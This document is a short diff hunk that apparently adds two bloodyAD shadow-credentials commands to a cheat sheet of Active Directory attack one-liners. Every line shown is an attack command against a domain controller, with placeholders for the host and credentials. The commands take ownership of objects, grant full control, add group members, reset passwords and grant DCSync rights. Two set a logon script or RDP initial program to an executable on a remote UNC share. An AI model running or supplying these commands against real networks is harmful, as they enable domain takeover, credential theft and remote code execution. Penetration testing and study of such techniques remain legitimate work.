@@ -22,6 +22,8 @@ bloodyAD -H "$DC_HOST" -d "$DOMAIN" -u "$USER" -p "$PASSWORD" set owner "$TARGET
 bloodyAD -H "$DC_HOST" -d "$DOMAIN" -u "$USER" -p "$PASSWORD" add genericAll "$TARGET" "$USER"
 bloodyAD -H "$DC_HOST" -d "$DOMAIN" -u "$USER" -p "$PASSWORD" add groupMember "$TARGET_GROUP" "$TARGET_USER"
 bloodyAD -H "$DC_HOST" -d "$DOMAIN" -u "$USER" -p "$PASSWORD" set password "$TARGET_USER" "$NEW_PASSWORD"
+bloodyAD -H "$DC_HOST" -d "$DOMAIN" -u "$USER" -p "$PASSWORD" add shadowCredentials "$TARGET_OBJECT"
+bloodyAD -H "$DC_HOST" -d "$DOMAIN" -u "$USER" -p "$PASSWORD" -k add shadowCredentials "$TARGET_OBJECT"
 bloodyAD -H "$DC_HOST" -d "$DOMAIN" -u "$USER" -p "$PASSWORD" add dcsync "$USER"
 bloodyAD -H "$DC_HOST" -d "$DOMAIN" -u "$USER" -p "$PASSWORD" set object "$TARGET" msTSInitialProgram -v "\\\\$(fzf-ip)\\share\\file.exe"
 bloodyAD -H "$DC_HOST" -d "$DOMAIN" -u "$USER" -p "$PASSWORD" set object "$TARGET" scriptPath -v "\\\\$(fzf-ip)\\share\\file.exe"
